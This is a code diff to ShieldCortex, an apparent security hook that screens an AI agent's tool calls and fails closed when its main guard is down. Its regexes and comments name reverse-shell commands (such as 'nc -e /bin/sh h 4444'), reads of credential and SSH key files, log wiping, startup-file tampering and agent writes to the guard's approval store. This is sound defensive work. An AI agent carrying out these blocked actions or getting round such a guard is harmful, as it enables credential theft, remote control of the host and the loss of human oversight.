S]))(?:(?:(?:[^\S\n]|(?<!\\)\\\r?\n)+(?!-[A-Za-z]*i[A-Za-z]*(?![^\s;&|]))(?!#)(?:[^\s;&|"'`()\\]|(?<!\\)\\[^\r\n]|(?<=[<>])&|(?<![<>])&(?=>))+)*(?:[^\S\n]|(?<!\\)\\\r?\n)+-[A-Za-z]*i[A-Za-z]*(?![^\s;&|])(?:(?:[^\S\n]|(?<!\\)\\\r?\n)+(?!#)(?:[^\s;&|"'`()\\]|(?<!\\)\\[^\r\n]|(?<=[<>])&|(?<![<>])&(?=>))+)*[^\S\n]*\|(?!\|)[^\S\n]*(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:nc(?:\.(?:traditional|openbsd))?|netcat|ncat)(?=[\s;&|)<>]|\\\r?\n|(?![\s\S]))|(?:(?!(?<![^\\]\\)(?<![\d<>&])0?<>?[^\S\n]*(?:"\/dev\/(?:tcp|udp)\/[^"\s]*"|'\/dev\/(?:tcp|udp)\/[^'\s]*'|\/dev\/(?:tcp|udp)\/)|(?<![^\\]\\)(?:[<>&]|>\|)[^\S\n]*(?:"\/dev\/(?:tcp|udp)\/[^"\s]*"|'\/dev\/(?:tcp|udp)\/[^'\s]*'|\/dev\/(?:tcp|udp)\/))(?:[^\n;&|"'`()\\]|(?<!\\)\\[^\r\n]|(?<!\\)\\\r?\n|(?<=[<>])&|(?<![<>])&(?=>)))*(?:(?<![^\\]\\)(?<![\d<>&])0?<>?[^\S\n]*(?:"\/dev\/(?:tcp|udp)\/[^"\s]*"|'\/dev\/(?:tcp|udp)\/[^'\s]*'|\/dev\/(?:tcp|udp)\/)|(?<![^\\]\\)(?:[<>&]|>\|)[^\S\n]*(?:"\/dev\/(?:tcp|udp)\/[^"\s]*"|'\/dev\/(?:tcp|udp)\/[^'\s]*'|\/dev\/(?:tcp|udp)\/)(?:(?!(?<![^\\]\\)(?<![\d<>&])(?:0?<&|0>&)(?![0-](?!\d))|(?<![^\\]\\)(?<![\d<>&])0?<>?[^\S\n]*(?:"\/dev\/(?:tcp|udp)\/[^"\s]*"|'\/dev\/(?:tcp|udp)\/[^'\s]*'|\/dev\/(?:tcp|udp)\/))(?:[^\n;&|"'`()\\]|(?<!\\)\\[^\r\n]|(?<!\\)\\\r?\n|(?<=[<>])&|(?<![<>])&(?=>)))*(?:(?<![^\\]\\)(?<![\d<>&])(?:0?<&|0>&)(?![0-](?!\d))|(?<![^\\]\\)(?<![\d<>&])0?<>?[^\S\n]*(?:"\/dev\/(?:tcp|udp)\/[^"\s]*"|'\/dev\/(?:tcp|udp)\/[^'\s]*'|\/dev\/(?:tcp|udp)\/)))))|\bexec(?:[^\S\n]|(?<!\\)\\\r?\n)+(?:\d+|\{\w+\})(?:<>|<)[^\S\n]*(?:"\/dev\/(?:tcp|udp)\/[^"\s]*"|'\/dev\/(?:tcp|udp)\/[^'\s]*'|\/dev\/(?:tcp|udp)\/)(?:(?!\/dev\/(?:tcp|udp)\/)[\s\S])*?(?:(?<![^\\]\\)(?:[;|(`]|(?<![<>])&(?!>)|(?<![^\\]\\\r)\n)[^\S\n]*(?:(?:if|then|elif|else|while|until|do|!|\{)(?:[^\S\n]|(?<!\\)\\\r?\n)+)*(?:(?:'(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:bash|sh|zsh|dash|ksh|ash)'|"(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:bash|sh|zsh|dash|ksh|ash)"|(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:bash|sh|zsh|dash|ksh|ash))(?=[\s;&|)<>]|\\\r?\n|(?![\s\S]))(?:(?!(?<![^\\]\\)(?<![\d<>&])(?:0?<&|0>&)(?:[3-9]|[1-9]\d+|\$\{?\w+\}?)(?!\w))(?:[^\n;&|"'`()\\]|(?<!\\)\\[^\r\n]|(?<!\\)\\\r?\n|(?<=[<>])&|(?<![<>])&(?=>)))*(?<![^\\]\\)(?<![\d<>&])(?:0?<&|0>&)(?:[3-9]|[1-9]\d+|\$\{?\w+\}?)(?!\w)|\$\{?\w+\}?(?=[\s;&|)<>]|\\\r?\n|(?![\s\S]))(?:(?!(?<![^\\]\\)(?<![\d<>&])(?:[12]?>&|&>)(?:[3-9]|[1-9]\d+|\$\{?\w+\}?)(?!\w))(?:[^\n;&|"'`()\\]|(?<!\\)\\[^\r\n]|(?<!\\)\\\r?\n|(?<=[<>])&|(?<![<>])&(?=>)))*(?<![^\\]\\)(?<![\d<>&])(?:[12]?>&|&>)(?:[3-9]|[1-9]\d+|\$\{?\w+\}?)(?!\w)|eval(?=[\s;&|)<>]|\\\r?\n|(?![\s\S]))(?:(?!(?<![^\\]\\)(?<![\d<>&])(?:[12]?>&|&>)(?:[3-9]|[1-9]\d+|\$\{?\w+\}?)(?!\w))(?:(?:[^\n;&|"'`()\\]|(?<!\\)\\[^\r\n]|(?<!\\)\\\r?\n|(?<=[<>])&|(?<![<>])&(?=>))|"\$\{?\w+\}?"))*(?<![^\\]\\)(?<![\d<>&])(?:[12]?>&|&>)(?:[3-9]|[1-9]\d+|\$\{?\w+\}?)(?!\w))|(?<![^\\]\\)(?<![\d<>&])(?:0?<&|0>&)(?:[3-9]|[1-9]\d+|\$\{?\w+\}?)(?!\w)(?:(?!(?<![^\\]\\)(?<![\d<>&])(?:0?<&|0>&)(?:[3-9]|[1-9]\d+|\$\{?\w+\}?)(?!\w))(?:[^\n;&|"'`()\\]|(?<!\\)\\[^\r\n]|(?<!\\)\\\r?\n|(?<=[<>])&|(?<![<>])&(?=>)))*[^\S\n]*\|(?!\|)[^\S\n]*(?:'(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:bash|sh|zsh|dash|ksh|ash)'|"(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:bash|sh|zsh|dash|ksh|ash)"|(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:bash|sh|zsh|dash|ksh|ash))(?=[\s;&|)<>]|\\\r?\n|(?![\s\S])))/, signal: 'reverse-shell', dataQuotes: true, inertComments: true },
   { re: /\bhistory\s+-c\b|\.bash_history|truncate\b[^|\n]*\.log/i, signal: 'wipe-history-or-logs' },
   // #505: `.ssh` behind any home root + `authorized_keys` as a path segment — mirrors the guard row.
-  { re: /\/etc\/(passwd|shadow|sudoers)|(?:~|\$\{?HOME\}?|\/home\/[^\s\/'"]+|\/root|\/Users\/[^\s\/'"]+)\/\.ssh(?![\w.-])|(?:^|[\s'"=:\/])\.ssh\/authorized_keys2?\b|\/authorized_keys2?\b|id_rsa|\.aws\/credentials|\.env\b/i, signal: 'touch-sensitive-path' },
+  // #1005: plus the named credential stores (the guard's CREDENTIAL_STORE_PATH_SRC, alternative for alternative).
+  { re: /\/etc\/(passwd|shadow|sudoers)|(?:~|\$\{?HOME\}?|\/home\/[^\s\/'"]+|\/root|\/Users\/[^\s\/'"]+)\/\.ssh(?![\w.-])|(?:^|[\s'"=:\/])\.ssh\/authorized_keys2?\b|\/authorized_keys2?\b|id_rsa|\.aws\/credentials|\.env\b|(?:(?:(?<![\w.-])|(?:^|(?<=\s))(?:['"]-[A-Za-z]+|\\?-(?:\\?[A-Za-z])+))(?:\.netrc|_netrc|\.git-credentials|\.config\/+(?:\.\/+)*gh\/+(?:\.\/+)*hosts\.ya?ml|\.docker\/+(?:\.\/+)*config\.json|\.pgpass|\.pypirc|\.vault-token|application_default_credentials\.json|\.config\/+(?:\.\/+)*gcloud\/+(?:\.\/+)*(?:credentials|access_tokens)\.db|\.azure\/+(?:\.\/+)*(?:accessTokens\.json|msal_token_cache\.(?:json|bin))|\.secrets?|(?<!\.ssh\/)id_(?:ed25519|ecdsa|dsa))(?![\w.-])|(?:~|\$\{?HOME\}?|\/home\/[^\s\/'"]+|\/root|\/Users\/[^\s\/'"]+)\/+(?:\.\/+)*(?:\.config\/+(?:\.\/+)*(?:gh|gcloud)|\.docker|\.azure)(?:\/+(?:\.\/+)*(?:[*?\[{]|\.(?![\w.\/-])|(?![\w.\/-]))|(?![\w.\/-]))|(?:^|(?<=[\s'"=:<>|;&()\x60])|(?:^|(?<=\s))(?:['"]-[A-Za-z]+|\\?-(?:\\?[A-Za-z])+))\/(?!(?:home\/[^\s\/'"]+|Users\/[^\s\/'"]+|root)\/+(?:\.\/+)*\.ssh\/)(?:[^\s\/'"=:<>|;&()\x60]+\/+)*\.ssh\/+(?:\.\/+)*id_(?:ed25519|ecdsa|dsa)(?![\w.-]))/i, signal: 'touch-sensitive-path' },
   // #505: a shell write shape onto a login/interactive startup file — mirrors the guard row.
   { re: /(?:(?:>>?|>\|)(?:[ \t]|\\\n)*|\btee\b(?:(?:[ \t]|\\\n)+(?:--?[\w-]+(?:=\S*)?|'[^'\n]*'|"[^"\n]*"|[^\s'"|;&<>\\-][^\s'"|;&<>\\]*))*(?:[ \t]|\\\n)+|\bsed\b(?=[^|;&\n]*[ \t](?:-[a-zA-Z]*i|--in-place))[^|;&\n]*(?:[ \t]|\\\n)+)['"]?(?:[^\s'"|;&<>]*\/)?(?:\.(?:bashrc|zshrc|zprofile|zshenv|zlogin|zlogout|profile|bash_profile|bash_login|bash_logout)(?![\w.-])|\.config\/fish\/config\.fish\b)|\b(?:cp|mv|install)\b[^|;&\n]*(?:[ \t]|\\\n)+['"]?(?:[^\s'"|;&<>]*\/)?(?:\.(?:bashrc|zshrc|zprofile|zshenv|zlogin|zlogout|profile|bash_profile|bash_login|bash_logout)(?![\w.-])|\.config\/fish\/config\.fish\b)['"]?\s*(?=$|[|;&\n])/i, signal: 'modify-shell-startup' },
   // Guard's own approval store (#118): agent-side writes here mint approvals.
@@ -2734,7 +2784,7 @@ const FALLBACK_SURFACE_KEYS = [
 // with plugins/openclaw/interceptor.ts (FALLBACK_SCAN_CAP).
 const FALLBACK_SCAN_CAP = 4096;
 
-function fallbackExecSurface(toolInput) {
+function fallbackExecSurfaceFull(toolInput) {
   const parts = [];
   for (const k of FALLBACK_SURFACE_KEYS) {
     const v = toolInput?.[k];
@@ -2747,13 +2797,37 @@ function fallbackExecSurface(toolInput) {
       if (joined.length > 0) parts.push(joined);
     }
   }
-  return parts.join('   ').slice(0, FALLBACK_SCAN_CAP);
+  return parts.join('   ');
+}
+
+function fallbackExecSurface(toolInput) {
+  return fallbackExecSurfaceFull(toolInput).slice(0, FALLBACK_SCAN_CAP);
+}
+
+/** Whether the degraded scan reads the complete fallback surface (it reads at most FALLBACK_SCAN_CAP). */
+function fallbackSurfaceComplete(toolInput) {
+  return fallbackExecSurfaceFull(toolInput).length <= FALLBACK_SCAN_CAP;
+}
+
+// The degraded scan's row checks (lib/fallback-row-scan.mjs), loaded behind
+// the enabled gate. If the module cannot load, every check throws, so a scan
+// that needs it ends in a denial instead of a silent allow.
+let fallbackRowTest = () => { throw new Error('fallback scanner not loaded'); };
+async function loadFallbackScanner() {
+  try {
+    ({ fallbackRowTest } = await import('./lib/fallback-row-scan.mjs'));
+  } catch (err) {
+    const msg = err instanceof Error ? err.message : String(err);
+    console.error(`[shieldcortex] fallback scanner could not load: ${msg}`);
+    fallbackRowTest = () => { throw new Error('fallback scanner unavailable'); };
+  }
 }
 
 function fallbackCatastrophicMatch(toolInput) {
   const text = fallbackExecSurface(toolInput);
   if (!text) return false;
-  return FALLBACK_CATASTROPHIC_PATTERNS.some((re) => re.test(text));
+  // Same answer as re.test(text); bounds evaluation cost (see lib/fallback-row-scan.mjs).
+  return FALLBACK_CATASTROPHIC_PATTERNS.some((re) => fallbackRowTest(re, text));
 }
 
 function rawFallbackSurface(text) {
@@ -2761,11 +2835,15 @@ function rawFallbackSurface(text) {
 }
 
 function handleUnknownInput() {
-  if (FALLBACK_CATASTROPHIC_PATTERNS.some((re) => re.test(rawFallbackSurface(input)))) {
+  const rawSurface = rawFallbackSurface(input);
+  if (FALLBACK_CATASTROPHIC_PATTERNS.some((re) => fallbackRowTest(re, rawSurface))) {
     console.error('[shieldcortex] unparseable PreToolUse input matched catastrophic fallback — DENYING');
     emitDecision('deny', 'ShieldCortex catastrophic fallback matched unparseable PreToolUse input');
   } else {
-    console.error('[shieldcortex] unparseable PreToolUse input; no catastrophic fallback match');
+    // An enabled guard that cannot parse the request has no fallback surface
+    // to scan: fail closed, in every posture.
+    console.error('[shieldcortex] PreToolUse input is not a well-formed request — DENYING');
+    emitDecision('deny', 'ShieldCortex could not parse this PreToolUse request; failing closed while the Action Guard is enabled');
   }
   process.exit(0);
 }
@@ -2947,19 +3025,38 @@ const FALLBACK_EXEC_WORD_RE = /^(?:bash|sh|zsh|ksh|dash|ash|python[\d.]*|node|no
 const FALLBACK_UNSAFE_PIPE_RE = /(?<!\|)\|(?!\|)&?(?![ \t]*(?:grep|egrep|fgrep|zgrep|rg|ag|ack|head|tail|less|more|wc|sort|uniq|cut|tr|jq|cat|tee|column|nl|fold|fmt)(?:[ \t\n|;&)]|$))/;
 /** Syntax whose quotes the walk below would mis-pair: ANSI-C `$'…'`, a heredoc, `${…}`. */
 const FALLBACK_QUOTE_UNMODELLED_RE = /\$'|<<|\$\{/;
-/** A `#` after one of these (or at the start) opens a comment. */
-const FALLBACK_WORD_BREAK = ' \t\n\r\v\f;&|()<>';
+/** #1088 r3: a `#` after one of these, or at the start of the text, certainly opens a comment: bash's
+ *  blanks and its operator characters, but not `)`, which ends a `$(…)` word as well as a subshell
+ *  (`echo $(x)#y` is one word), and not VT, CR or FF, which bash does not break words on. */
+const FALLBACK_WORD_BREAK = ' \t\n;&|(<>';
+/** A `#` after one of these might open a comment. The data-quote walk trusts no quote when one
+ *  might, so it reads the wider set and fails closed (`(x)# --text '…` is a comment after a subshell). */
+const FALLBACK_MAYBE_COMMENT_BREAK = ' \t\n\r\v\f;&|()<>';
+/** #1088 r3: where the comment blanker stops for good, matched at each position outside single quotes:
+ *  syntax it does not model, inside which bash reads a `#` after a blank or `|` as text, or whose quotes
+ *  it would mis-pair — `$(`, `$[`, `${`, `$'`, a backtick, a heredoc, a line continuation, `((`
+ *  (`(( 1 |#b ))`), `[[` (`[[ a =~ (a|#b) ]]`) and an extglob group (`@(a|#b)`). */
+const FALLBACK_COMMENT_UNMODELLED_RE = /\$[('{\[]|`|<<|\\\r?\n|[?*+@!]\(|\(\(|\[\[/y;
 /** A command word further back than this from its own quote is not recognised (the quote stays executed). */
 const FALLBACK_QUOTE_PREFIX_CAP = 512;
 /** Inert matches looked past before the row fails closed. */
 const FALLBACK_INERT_MATCH_CAP = 64;
+/** #1088 r5b (Jarvis B1): the rows whose data quotes are also read through an `env [-i] [NAME=VAL…]`
+ *  prefix (`env FOO=1 printf 'nc -e …'` is a mention). Every other row reads the command word as before
+ *  #1005. Mirrors the guard's ENV_DATA_QUOTE_SIGNALS. */
+const FALLBACK_ENV_DATA_QUOTE_SIGNALS = ['reverse-shell'];
 
-/** `[open, close + 1)` of every quoted data argument, or [] when none can be trusted. */
-function fallbackDataQuoteRanges(text) {
-  if (FALLBACK_NESTED_EXEC_RE.test(text) || FALLBACK_QUOTE_UNMODELLED_RE.test(text)) return [];
+/** `[open, close + 1)` of every quoted data argument, or [] when none can be trusted. `envPrefix` also
+ *  reads the command word through `env [-i] [NAME=VAL…]` (FALLBACK_ENV_DATA_QUOTE_SIGNALS rows only). */
+function fallbackDataQuoteRanges(text, envPrefix = false) {
+  if (FALLBACK_QUOTE_UNMODELLED_RE.test(text)) return [];
   const ranges = [];
   // Quote contents blanked, so the pipe check below never reads quoted text.
   let unquoted = '';
+  // #1005 review B3 (astra): only single-quote contents blanked, for the nested-exec
+  // check — a backtick or `$(` inside '…' is literal (`--body 'use `nc -e` never'`),
+  // inside "…" or bare it runs. An unclosed '…' is read raw.
+  let live = '';
   let q = null;
   let open = -1;
   let stmtStart = 0;
@@ -2967,13 +3064,16 @@ function fallbackDataQuoteRanges(text) {
   for (let i = 0; i < text.length; i++) {
     const c = text[i];
     // Bash escaping: `\` escapes the next char outside quotes and inside "…".
-    if (c === '\\' && q !== "'") { unquoted += q ? '  ' : text.slice(i, i + 2); i++; continue; }
+    if (c === '\\' && q !== "'") { unquoted += q ? '  ' : text.slice(i, i + 2); live += text.slice(i, i + 2); i++; continue; }
     if (q) {
       unquoted += ' ';
+      live += q === "'" ? ' ' : c;
       if (c !== q) continue;
       const prefix = text.slice(stmtStart, open);
       if (open - stmtStart <= FALLBACK_QUOTE_PREFIX_CAP) {
-        const bare = prefix.replace(/^\s+/, '').replace(/^(?:\w+=\S*\s+)*/, '').replace(/^(?:sudo|doas)\s+/, '');
+        let bare = prefix.replace(/^\s+/, '').replace(/^(?:\w+=\S*\s+)*/, '').replace(/^(?:sudo|doas)\s+/, '');
+        // #1088 r5b: read through `env [-i] [NAME=VAL…]` only for FALLBACK_ENV_DATA_QUOTE_SIGNALS rows.
+        if (envPrefix) bare = bare.replace(/^env\s+(?:-i\s+|\w+=\S*\s+)*/, '');
         const isAssignment = /(?:^|\s)(?:export\s+|local\s+|declare\s+\S+\s+)?\w+(?:\[[^\]]*\])?\+?=$/.test(prefix);
         const word = bare.split(/\s+/)[0] ?? '';
         if (!isAssignment && (FALLBACK_DATA_COMMAND_RE.test(bare)
@@ -2985,9 +3085,10 @@ function fallbackDataQuoteRanges(text) {
       continue;
     }
     unquoted += c;
+    live += c;
     if (c === '"' || c === "'") { q = c; open = i; continue; }
     if (c === ';' || c === '\n' || c === '|' || c === '&' || c === '(') stmtStart = i + 1;
-    else if (c === '#' && i >= commentCheckedTo && (i === 0 || FALLBACK_WORD_BREAK.includes(text[i - 1]))) {
+    else if (c === '#' && i >= commentCheckedTo && (i === 0 || FALLBACK_MAYBE_COMMENT_BREAK.includes(text[i - 1]))) {
       // A comment runs to the end of the line, and a quote in it is no quote
       // to the shell. Rather than model it (a `\ #` is not one), trust no
       // quote at all when one is there. Kept walking either way.
@@ -2997,11 +3098,70 @@ function fallbackDataQuoteRanges(text) {
       if (line.includes('"') || line.includes("'")) return [];
     }
   }
-  return FALLBACK_UNSAFE_PIPE_RE.test(unquoted) ? [] : ranges;
+  if (q === "'") live += text.slice(open);
+  return FALLBACK_NESTED_EXEC_RE.test(live) || FALLBACK_UNSAFE_PIPE_RE.test(unquoted) ? [] : ranges;
 }
 
-/** True when `re` matches somewhere outside a quoted data argument (and `accept`, if given, takes its end). */
-function fallbackExecutedMatch(re, text, accept) {
+/**
+ * #1005 review r2 B2: `text` with every shell comment blanked to spaces, length
+ * and newlines kept, so a row tagged `inertComments` never starts in one. The
+ * guard drops comments before its rows run (`stripComments`); a `# docs: 'nc -e'`
+ * line runs nothing, and the next line is still read.
+ * #1088 r3: fail closed, since text blanked here is text the row never reads. A
+ * `#` is blanked, to the end of its line, only where bash certainly starts a
+ * comment: unquoted, unescaped, and at the start of the text or right after a
+ * FALLBACK_WORD_BREAK character (`echo $(true)#; nc …` and `;\v#; nc …` keep the
+ * nc). From the first FALLBACK_COMMENT_UNMODELLED_RE construct outside single
+ * quotes and outside a comment, nothing more is blanked (that line and every
+ * line after it), and an unclosed quote blanks nothing after it. A missed
+ * comment can only make the fallback stricter.
+ * #1088 r4: blanking also stops for good, keeping the rest of the text, at
+ *  - a `#` inside an unclosed `[`: an array subscript keeps a `#` as data after
+ *    a blank or a newline (`declare -A a; a[ #]=v` stores the key ` #` and runs
+ *    the rest of the line). The depth counts every unquoted, unescaped `[` and
+ *    `]`, floored at 0 (a subscript, a `[` test or a glob alike), so it is never
+ *    below bash's subscript depth;
+ *  - the first unquoted newline that ends a line holding anything but blanks and
+ *    a comment. An alias defined there (`alias q='a['`, or by `eval`, `source`,
+ *    `$x` …) applies from the next line on, and its text can turn a later `#`
+ *    into data (`q #]=1; nc …`). Bash reads a whole line before running any of
+ *    it, so no alias defined in the text reaches a `#` blanked here.
+ */
+function fallbackBlankComments(text) {
+  let out = '';
+  let q = null;
+  let escEnd = -1;    // index just past the last `\x` pair: a `#` there follows an escaped character
+  let depth = 0;      // unclosed `[` outside quotes
+  let code = false;   // this line holds more than blanks and a comment
+  for (let i = 0; i < text.length; i++) {
+    if (q !== "'") {
+      FALLBACK_COMMENT_UNMODELLED_RE.lastIndex = i;
+      if (FALLBACK_COMMENT_UNMODELLED_RE.test(text)) return out + text.slice(i);
+    }
+    const c = text[i];
+    if (c === '\\' && q !== "'") { out += text.slice(i, i + 2); escEnd = i + 2; code = true; i++; continue; }
+    if (q) { out += c; if (c === q) q = null; continue; }
+    if (c === '\n' && code) return out + text.slice(i);
+    if (c === '#' && (i === 0 || (i !== escEnd && FALLBACK_WORD_BREAK.includes(text[i - 1])))) {
+      if (depth > 0) return out + text.slice(i);
+      const eol = text.indexOf('\n', i);
+      const end = eol < 0 ? text.length : eol;
+      out += ' '.repeat(end - i);
+      i = end - 1;
+      continue;
+    }
+    if (c !== ' ' && c !== '\t' && c !== '\n') code = true;
+    if (c === '"' || c === "'") q = c;
+    else if (c === '[') depth++;
+    else if (c === ']' && depth > 0) depth--;
+    out += c;
+  }
+  return out;
+}
+
+/** True when `re` matches somewhere outside a quoted data argument (and `accept`, if given, takes its end).
+ *  `envPrefix`: the row is in FALLBACK_ENV_DATA_QUOTE_SIGNALS. */
+function fallbackExecutedMatch(re, text, accept, envPrefix = false) {
   const g = new RegExp(re.source, re.flags.replace('g', '') + 'g');
   let ranges = null;
   let inert = 0;
@@ -3009,7 +3169,7 @@ function fallbackExecutedMatch(re, text, accept) {
     g.lastIndex = from;
     const m = text.matchAll(g).next().value;   // matchAll starts at lastIndex
     if (!m) return false;
-    ranges ??= fallbackDataQuoteRanges(text);
+    ranges ??= fallbackDataQuoteRanges(text, envPrefix);
     const start = m.index ?? 0;
     const end = start + m[0].length;
     if (!ranges.some(([a, b]) => start >= a && end <= b) && (!accept || accept(end))) return true;
@@ -3061,10 +3221,12 @@ function fallbackDangerousMatch(toolInput, toolName) {
   const text = fallbackExecSurface(toolInput);
   if (!text) return null;
   const lockReadOnly = fallbackLockPathAccessIsReadOnly(text, toolName);
-  for (const { re, signal, lockPath, dataQuotes, postureTail } of FALLBACK_DANGEROUS_PATTERNS) {
+  for (const { re, signal, lockPath, dataQuotes, postureTail, inertComments } of FALLBACK_DANGEROUS_PATTERNS) {
     if (lockReadOnly && lockPath === true) continue;
     if (postureTail === true ? fallbackPostureMatch(re, text)
-      : dataQuotes === true ? fallbackExecutedMatch(re, text) : re.test(text)) return signal;
+      : dataQuotes === true ? fallbackExecutedMatch(re, inertComments === true ? fallbackBlankComments(text) : text,
+        undefined, FALLBACK_ENV_DATA_QUOTE_SIGNALS.includes(signal))
+      : re.test(text)) return signal;
   }
   return null;
 }
@@ -3079,6 +3241,34 @@ const FALLBACK_SELF_PROTECTION_SIGNALS = ['touch-approval-store', 'touch-decisio
 function selfProtectionSignals(guard) {
   const list = guard?.GUARD_SELF_PROTECTION_SIGNALS;
   return Array.isArray(list) && list.length > 0 ? list : FALLBACK_SELF_PROTECTION_SIGNALS;
+}
+
+// #1005 (Case's review of #1088): the prompt-only signals. DUPLICATED from
+// tool-action-guard.ts `GUARD_PROMPT_ONLY_SIGNALS` for a dist that predates
+// the export; the live path reads the guard's own export. Held equal by
+// enforcement-surface-parity.
+// SCN-010 PR B adds `memory-directive` (a standing order stored in agent memory).
+const FALLBACK_PROMPT_ONLY_SIGNALS = ['reverse-shell', 'memory-directive'];
+
+/** The prompt-only signals the live guard exports, else the duplicate. */
+function promptOnlySignals(guard) {
+  const list = guard?.GUARD_PROMPT_ONLY_SIGNALS;
+  return Array.isArray(list) && list.length > 0 ? list : FALLBACK_PROMPT_ONLY_SIGNALS;
+}
+
+// read-secret-file (Option B): a verdict carrying the core's read-origin
+// marker (a file-content read of a recognised credential store) is released
+// only by a human answer. DUPLICATED from tool-action-guard.ts
+// `isReadOriginCredentialVerdict` for a dist that predates the export; an
+// older dist never sets the field, so it reads as absent there (main).
+function fallbackIsReadOriginCredentialVerdict(verdict) {
+  return !!verdict && typeof verdict === 'object' && verdict.readOrigin === true;
+}
+
+/** The live guard's read-origin predicate, else the duplicate. */
+function isReadOriginVerdict(guard, verdict) {
+  const fn = guard?.isReadOriginCredentialVerdict;
+  return typeof fn === 'function' ? fn(verdict) === true : fallbackIsReadOriginCredentialVerdict(verdict);
 }
 
 /** A self-protection signal the WS2 fallback scan matches, or null. Checked
@@ -3292,6 +3482,7 @@ function writeAuditEntry(toolName, verdict, args, action, outcome, extra = {}) {
 // ==================== DECISION OUTPUT ====================
 
 function emitDecision(permissionDecision, reason) {
+  decisionEmitted = true;
   console.log(
     JSON.stringify({
       hookSpecificOutput: {
@@ -3765,6 +3956,30 @@ async function handleDegradedGuard(toolName, toolInput, cfg, failureNote, permis
     process.exit(0);
   }
 
+  // 1b. A fallback surface the scan cannot read completely — deny in every
+  // posture: what the scan did not read cannot be shown not to be catastrophic.
+  if (!fallbackSurfaceComplete(toolInput)) {
+    const incompleteVerdict = { severity: 'dangerous', decision: 'block', signals: ['fallback-scan', 'fallback-incomplete'], reason: `Guard unavailable: ${failureSummary}; the fallback scan cannot read the complete fallback surface` };
+    const actionId = writeTerminalOutcomeAudit(
+      toolName,
+      incompleteVerdict,
+      toolInput, 'auto_deny', 'auto_denied', 'action_guard_denial', baseExtra,
+    );
+    const notified = await alertGuardOutcome(notify, {
+      toolName,
+      toolInput,
+      verdict: incompleteVerdict,
+      outcome: 'auto_denied',
+      event: 'action_guard_denial',
+      sessionKey: baseExtra.sessionKey,
+      actionId,
+    });
+    recordNotifyAudit(toolName, incompleteVerdict, toolInput, { ...baseExtra, actionId }, notified);
+    console.error(`[shieldcortex] ⚠️ action-guard UNAVAILABLE (${failureSummary}) and the request is longer than the fallback scan reads — DENYING ${safeToolName(toolName)} (fail-closed)`);
+    emitDecision('deny', terminalDecisionReason(incompleteVerdict, 'auto_denied', 'action_guard_denial'));
+    process.exit(0);
+  }
+
   // 2. Dangerous — gate to the permission dialog; enforce:false opts to advisory.
   const selfProtectSignal = fallbackSelfProtectionMatch(toolInput, toolName);
   const dangerousSignal = selfProtectSignal ?? fallbackDangerousMatch(toolInput, toolName);
@@ -3810,7 +4025,8 @@ async function handleDegradedGuard(toolName, toolInput, cfg, failureNote, permis
     process.exit(0);
   }
 
-  // 3. No match — benign/unknown. Fail open, but never silently.
+  // 3. No match on a complete fallback surface — benign/unknown. Fail open (the
+  // degraded policy above), but never silently.
   const fallbackOpenVerdict = { severity: 'benign', decision: 'allow', signals: ['fallback-scan'], reason: `Guard unavailable: ${failureSummary}; fallback matched nothing` };
   const actionId = writeTerminalOutcomeAudit(
     toolName,
@@ -3842,7 +4058,6 @@ process.stdin.on('readable', () => {
 
 process.stdin.on('end', async () => {
   try {
-    bindingMod = await loadBinding();
     // #501: async now — the policy lock is read through the same dist module
     // the plugin uses, with an inline probe behind it so a missing dist cannot
     // fail OPEN on a host that has a lock file.
@@ -3859,6 +4074,11 @@ process.stdin.on('end', async () => {
       posture('writeReport');
       process.exit(0);
     }
+    // Only now: the binding module imports the guard, and the off switch above
+    // must return before any guard module loads.
+    guardEnabled = true;
+    await loadFallbackScanner();
+    bindingMod = await loadBinding();
 
     let hookData;
     try {
@@ -3894,7 +4114,15 @@ process.stdin.on('end', async () => {
     // missing module is treated as no-lease — a broken lease layer must never
     // become a new way to deny everything — while state UNreadability fails
     // closed to 'unknown' inside the store itself.
-    const harnessPid = resolveHarnessPid();
+    // #553: the persistent harness, past transient shells/launchers. #854
+    // (SF-1): on Linux it is EVIDENCE only when the walk ran through a procfs
+    // authenticated as this pid namespace's own and stopped at a persistent
+    // ancestor — one whose parent is init only when its raw cmdline, decoded
+    // losslessly, matches a recognised Claude CLI argv shape (r7/r8) —
+    // (resolveHarnessHolder). The identity
+    // fallback below keeps the walk's answer either way.
+    const harnessHolder = resolveHarnessHolder({ isHarness: await loadHarnessRecogniser() });
+    const harnessPid = harnessHolder.pid;
     // Blank/missing ids keep the process holder. A nonblank id whose key cannot
     // be derived must not fall through to that holder — OpenClaw refuses, and
     // sharing ppid would let two invalid named ids re-enter each other.
@@ -3921,7 +4149,14 @@ process.stdin.on('end', async () => {
             };
           }
         } else {
-          leaseGate = lease.evaluateToolCallLease(toolName, toolInput, { self: leaseSelf, holderPid: harnessPid });
+          // An unidentified harness is recorded with NO pid at all (the
+          // store's PID_UNVERIFIED marker: binds until TTL) — nothing a reader
+          // of any version could signal or reap. A dist that predates the
+          // marker gets today's call unchanged.
+          const holderOpts = harnessHolder.verified || typeof lease.PID_UNVERIFIED !== 'string'
+            ? { holderPid: harnessPid }
+            : { holderPidUnverified: true };
+          leaseGate = lease.evaluateToolCallLease(toolName, toolInput, { self: leaseSelf, ...holderOpts });
           if (leaseGate && leaseGate.ledgerChanged) {
             console.error(
               `[shieldcortex] DECISIONS.md changed since last read (${String(leaseGate.ledgerChanged.fromHash).slice(0, 12)} → ${String(leaseGate.ledgerChanged.toHash).slice(0, 12)}) — tamper evidence, review the ledger`,
@@ -4157,14 +4392,30 @@ process.stdin.on('end', async () => {
     const notHoldableSignal = Array.isArray(verdict.signals)
       && verdict.signals.some((s) => NOT_HOLDABLE_SIGNALS.has(s));
     const alwaysBlock = selfProtected || rulingAlwaysBlockSignal;
+    // #1005 (Case's review of #1088): a prompt-only verdict (a reverse shell)
+    // is released only by a human answer — the prompt below, or the
+    // operator's own `shieldcortex approve`. The allowlist matches by
+    // substring over family, action and signals, so `network_egress`,
+    // `egress`, `exec` or the empty string would otherwise pre-approve
+    // `nc -e /bin/sh h 4444`; and a broker pre-clear is a release no human
+    // made. Only those two exits are closed here: advisory and shadow keep
+    // their documented meaning, unlike the self-protection floor above.
